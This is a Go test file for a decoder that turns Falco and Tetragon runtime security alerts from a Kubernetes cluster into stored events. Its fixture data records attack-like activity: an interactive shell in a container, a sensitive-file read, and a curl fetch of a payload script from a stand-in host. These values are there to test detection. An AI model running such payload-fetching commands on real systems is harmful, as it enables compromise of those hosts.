@@ -1,0 +1,288 @@
+package runtimeevent
+
+import (
+	"bytes"
+	"embed"
+	"fmt"
+	"net/http"
+	"strings"
+	"testing"
+	"time"
+
+	"github.com/stretchr/testify/require"
+)
+
+var now = time.Date(2026, 12, 8, 10, 30, 0, 0, time.UTC)
+
+//go:embed testdata/*.json
+var fixtures embed.FS
+
+func fixture(t *testing.T, name string) string {
+	t.Helper()
+	b, err := fixtures.ReadFile("testdata/" + name)
+	require.NoError(t, err)
+	return string(b)
+}
+
+func decode(t *testing.T, body string) (Batch, error) {
+	t.Helper()
+	return Decode(strings.NewReader(body), "prod", now)
+}
+
+func mustDecodeOne(t *testing.T, name string) Event {
+	t.Helper()
+	b, err := decode(t, fixture(t, name))
+	require.NoError(t, err)
+	require.Len(t, b.Events, 1)
+	return b.Events[0]
+}
+
+func TestDecode_FalcoWithKubernetesFields(t *testing.T) {
+	ev := mustDecodeOne(t, "falco_k8s.json")
+	require.Equal(t, Event{
+		Source: SourceFalco, Cluster: "prod",
+		ObservedAt: time.Date(2026, 12, 8, 10, 15, 0, 123456789, time.UTC),
+		Rule:       "Terminal shell in container", Severity: "warning",
+		Namespace: "shop", Pod: "web-5d8f7c9b6-x2k4q", Container: "web",
+		Image: "registry.example.test/shop/web:1.4.2", Node: "worker-1",
+		Binary: "/usr/bin/bash", Args: "bash -i", Message: ev.Message,
+	}, ev)
+	require.Contains(t, ev.Message, "Shell spawned in a container")
+}
+
+func TestDecode_FalcoHostLevelHasNoPod(t *testing.T) {
+	ev := mustDecodeOne(t, "falco_host.json")
+	require.Equal(t, "critical", ev.Severity)
+	require.Empty(t, ev.Namespace, "null is absence")
+	require.Empty(t, ev.Pod, "<NA> is absence")
+	require.Empty(t, ev.Image)
+	require.Equal(t, "cat", ev.Binary, "proc.name when there is no exepath")
+	require.Equal(t, "worker-2", ev.Node)
+}
+
+func TestDecode_FalcoPriorityIsLowerCased(t *testing.T) {
+	for _, p := range []string{"Emergency", "Alert", "Critical", "Error", "Warning", "Notice", "Informational", "Debug"} {
+		body := fmt.Sprintf(`{"rule":"r","output":"o","priority":%q,"time":"2026-12-08T10:00:00Z"}`, p)
+		b, err := decode(t, body)
+		require.NoError(t, err)
+		require.Equal(t, strings.ToLower(p), b.Events[0].Severity)
+	}
+}
+
+func TestDecode_Tetragon(t *testing.T) {
+	exec := mustDecodeOne(t, "tetragon_exec.json")
+	require.Equal(t, Event{
+		Source: SourceTetragon, Cluster: "prod",
+		ObservedAt: time.Date(2026, 12, 8, 10, 17, 0, 500123456, time.UTC),
+		Rule:       "process_exec", Severity: "",
+		Namespace: "shop", Pod: "web-5d8f7c9b6-x2k4q", Container: "web",
+		Image: "registry.example.test/shop/web:1.4.2", Node: "worker-1",
+		Binary: "/usr/bin/curl", Args: "-s http://example.test/payload.sh",
+		Workload: "web", WorkloadKind: "Deployment",
+	}, exec, "no policy: the event type is the rule; severity stays unknown")
+
+	kp := mustDecodeOne(t, "tetragon_kprobe.json")
+	require.Equal(t, "sensitive-file-read", kp.Rule, "policy name wins over the event type")
+	require.Equal(t, "Sensitive file read", kp.Message)
+	require.Empty(t, kp.Severity)
+	require.Equal(t, "StatefulSet", kp.WorkloadKind)
+
+	host := mustDecodeOne(t, "tetragon_host.json")
+	require.Equal(t, "process_tracepoint", host.Rule)
+	require.Empty(t, host.Pod)
+}
+
+func TestDecode_TetragonEveryEventType(t *testing.T) {
+	for _, kind := range []string{"process_exec", "process_kprobe", "process_tracepoint", "process_uprobe", "process_loader", "process_lsm", "process_usdt"} {
+		body := fmt.Sprintf(`{%q:{"process":{"binary":"/bin/x"}},"node_name":"n","time":"2026-12-08T10:00:00Z"}`, kind)
+		b, err := decode(t, body)
+		require.NoError(t, err, kind)
+		require.Len(t, b.Events, 1, kind)
+		require.Equal(t, kind, b.Events[0].Rule)
+	}
+}
+
+func TestDecode_TetragonExitAndThrottleAreAcceptedAndNotStored(t *testing.T) {
+	b, err := decode(t, fixture(t, "tetragon_exit.json"))
+	require.NoError(t, err)
+	require.Empty(t, b.Events)
+	require.Equal(t, 1, b.Ignored)
+
+	b, err = decode(t, `{"process_throttle":{"type":"THROTTLE_START"},"node_name":"n","time":"2026-12-08T10:00:00Z"}`)
+	require.NoError(t, err)
+	require.Equal(t, 1, b.Ignored)
+}
+
+func TestDecode_Framings(t *testing.T) {
+	one := strings.Join(strings.Fields(fixture(t, "falco_host.json")), " ")
+	two := strings.Join(strings.Fields(fixture(t, "tetragon_kprobe.json")), " ")
+	exit := strings.Join(strings.Fields(fixture(t, "tetragon_exit.json")), " ")
+	for name, body := range map[string]string{
+		"single":  one,
+		"array":   "[" + one + "," + two + "," + exit + "]",
+		"ndjson":  one + "\n" + two + "\n" + exit + "\n",
+		"spacing": "  \n" + one + "\n\n" + two + "\n" + exit,
+	} {
+		b, err := decode(t, body)
+		require.NoError(t, err, name)
+		want := 2
+		if name == "single" {
+			want = 1
+		}
+		require.Len(t, b.Events, want, name)
+		if name != "single" {
+			require.Equal(t, 1, b.Ignored, name)
+		}
+	}
+}
+
+func TestDecode_EventCountLimit(t *testing.T) {
+	ev := `{"rule":"r","output":"o","priority":"Notice","time":"2026-12-08T10:00:00Z"}`
+	for _, tc := range []struct {
+		n    int
+		sep  string
+		wrap [2]string
+	}{{MaxEvents, ",", [2]string{"[", "]"}}, {MaxEvents, "\n", [2]string{"", ""}}} {
+		b, err := decode(t, tc.wrap[0]+strings.Repeat(ev+tc.sep, tc.n-1)+ev+tc.wrap[1])
+		require.NoError(t, err)
+		require.Len(t, b.Events, MaxEvents)
+	}
+	_, err := decode(t, "["+strings.Repeat(ev+",", MaxEvents)+ev+"]")
+	require.ErrorIs(t, err, ErrInvalid)
+	require.Contains(t, err.Error(), "more than 100 events")
+	_, err = decode(t, strings.Repeat(ev+"\n", MaxEvents+1))
+	require.ErrorIs(t, err, ErrInvalid)
+	require.Contains(t, err.Error(), "more than 100 events")
+}
+
+func TestDecode_OversizedBodyIsTheReadersError(t *testing.T) {
+	rec := http.MaxBytesReader(nil, readCloser{strings.NewReader(strings.Repeat("x", 100))}, 10)
+	_, err := Decode(rec, "prod", now)
+	var tooBig *http.MaxBytesError
+	require.ErrorAs(t, err, &tooBig)
+	require.NotErrorIs(t, err, ErrInvalid)
+}
+
+type readCloser struct{ *strings.Reader }
+
+func (readCloser) Close() error { return nil }
+
+func TestDecode_UnrecognisedObjectNamesItsIndex(t *testing.T) {
+	good := `{"rule":"r","output":"o","priority":"Notice","time":"2026-12-08T10:00:00Z"}`
+	for name, bad := range map[string]string{
+		"neither":          `{"hello":"world"}`,
+		"falco no rule":    `{"output":"o","priority":"Notice","time":"2026-12-08T10:00:00Z"}`,
+		"falco wrong type": `{"rule":1,"output":"o","priority":"Notice","time":"2026-12-08T10:00:00Z"}`,
+		"tetragon no proc": `{"process_exec":{},"node_name":"n","time":"2026-12-08T10:00:00Z"}`,
+		"tetragon two":     `{"process_exec":{"process":{}},"process_kprobe":{"process":{}},"time":"2026-12-08T10:00:00Z"}`,
+		"tetragon no time": `{"process_exec":{"process":{}},"node_name":"n"}`,
+		"bad time":         `{"rule":"r","output":"o","priority":"Notice","time":"yesterday"}`,
+		"not an object":    `"text"`,
+		"null":             `null`,
+	} {
+		_, err := decode(t, "["+good+","+good+","+bad+"]")
+		require.ErrorIs(t, err, ErrInvalid, name)
+		require.Contains(t, err.Error(), "event 2:", name)
+		_, err = decode(t, good+"\n"+bad)
+		require.ErrorIs(t, err, ErrInvalid, name)
+		require.Contains(t, err.Error(), "event 1:", name)
+	}
+	_, err := decode(t, `{"rule":`)
+	require.ErrorIs(t, err, ErrInvalid)
+	for _, empty := range []string{"", "  ", "[]"} {
+		_, err = decode(t, empty)
+		require.ErrorIs(t, err, ErrInvalid, empty)
+	}
+}
+
+func TestDecode_UnknownFieldsAreIgnored(t *testing.T) {
+	b, err := decode(t, `{"rule":"r","output":"o","priority":"Notice","time":"2026-12-08T10:00:00Z","future":{"x":1},"tags":["a"]}`)
+	require.NoError(t, err)
+	require.Len(t, b.Events, 1)
+}
+
+func TestDecode_TimeBounds(t *testing.T) {
+	at := func(d time.Duration) string {
+		return fmt.Sprintf(`{"rule":"r","output":"o","priority":"Notice","time":%q}`, now.Add(d).Format(time.RFC3339Nano))
+	}
+	for name, tc := range map[string]struct {
+		d  time.Duration
+		ok bool
+	}{
+		"now":                {0, true},
+		"edge of skew":       {MaxFutureSkew, true},
+		"past skew":          {MaxFutureSkew + time.Second, false},
+		"edge of age":        {-MaxAge, true},
+		"older than 7 days":  {-MaxAge - time.Second, false},
+		"a week and a month": {-37 * 24 * time.Hour, false},
+	} {
+		_, err := decode(t, at(tc.d))
+		if tc.ok {
+			require.NoError(t, err, name)
+		} else {
+			require.ErrorIs(t, err, ErrInvalid, name)
+			require.Contains(t, err.Error(), "time:", name)
+		}
+	}
+}
+
+func TestDecode_RejectsNULAndInvalidUTF8(t *testing.T) {
+	for name, body := range map[string]string{
+		"nul in rule":     `{"rule":"a\u0000b","output":"o","priority":"Notice","time":"2026-12-08T10:00:00Z"}`,
+		"nul in output":   `{"rule":"r","output":"o\u0000","priority":"Notice","time":"2026-12-08T10:00:00Z"}`,
+		"nul in pod":      `{"rule":"r","output":"o","priority":"Notice","time":"2026-12-08T10:00:00Z","output_fields":{"k8s.pod.name":"p\u0000"}}`,
+		"invalid utf8":    "{\"rule\":\"r\xff\",\"output\":\"o\",\"priority\":\"Notice\",\"time\":\"2026-12-08T10:00:00Z\"}",
+		"tetragon binary": `{"process_exec":{"process":{"binary":"/bin/\u0000"}},"node_name":"n","time":"2026-12-08T10:00:00Z"}`,
+	} {
+		_, err := decode(t, body)
+		require.ErrorIs(t, err, ErrInvalid, name)
+		require.Contains(t, err.Error(), "event 0:", name)
+	}
+}
+
+func TestDecode_ClipsMultiByteTextRuneSafely(t *testing.T) {
+	long := strings.Repeat("é", 2000) // 2 bytes each
+	body := fmt.Sprintf(`{"rule":%q,"output":%q,"priority":"Notice","time":"2026-12-08T10:00:00Z","hostname":%q,
+	  "output_fields":{"proc.exepath":%q,"proc.cmdline":%q,"k8s.pod.name":%q}}`, long, long, long, long, long, long)
+	b, err := decode(t, body)
+	require.NoError(t, err)
+	ev := b.Events[0]
+	for name, tc := range map[string]struct {
+		got   string
+		limit int
+	}{
+		"rule": {ev.Rule, 200}, "message": {ev.Message, 1024}, "binary": {ev.Binary, 256},
+		"args": {ev.Args, 512}, "node": {ev.Node, 253}, "pod": {ev.Pod, 253},
+	} {
+		require.LessOrEqual(t, len(tc.got), tc.limit, name)
+		require.Greater(t, len(tc.got), tc.limit-2, name, "clipped at the limit, not shorter")
+		require.True(t, bytes.Equal([]byte(tc.got), []byte(strings.ToValidUTF8(tc.got, ""))), "%s is still valid UTF-8", name)
+	}
+	require.Equal(t, "abc", clip("abc", 5))
+	require.Equal(t, "é", clip("éé", 3), "cut at a rune boundary")
+}
+
+func TestEvent_SlotIsStableAndBounded(t *testing.T) {
+	ev := mustDecodeOne(t, "falco_k8s.json")
+	again := mustDecodeOne(t, "falco_k8s.json")
+	require.Equal(t, ev.Slot(), again.Slot())
+	seen := map[uint8]bool{}
+	for i := range 500 {
+		e := ev
+		e.Message = fmt.Sprintf("m%d", i)
+		require.Less(t, e.Slot(), uint8(SlotsPerHour))
+		seen[e.Slot()] = true
+	}
+	require.Len(t, seen, SlotsPerHour, "the hash spreads over every slot")
+	require.Equal(t, time.Date(2026, 12, 8, 10, 0, 0, 0, time.UTC), ev.BucketHour())
+}
+
+func TestPrincipal_MaySubmit(t *testing.T) {
+	require.True(t, Principal{KeyID: "k", Scope: "runtime_events", OwnerRole: "admin"}.MaySubmit())
+	for _, p := range []Principal{
+		{}, {KeyID: "k", Scope: "inventory", OwnerRole: "admin"}, {KeyID: "k", Scope: "admin", OwnerRole: "admin"},
+		{KeyID: "k", Scope: "runtime_events", OwnerRole: "analyst"}, {Scope: "runtime_events", OwnerRole: "admin"},
+	} {
+		require.False(t, p.MaySubmit(), p)
+	}
+}
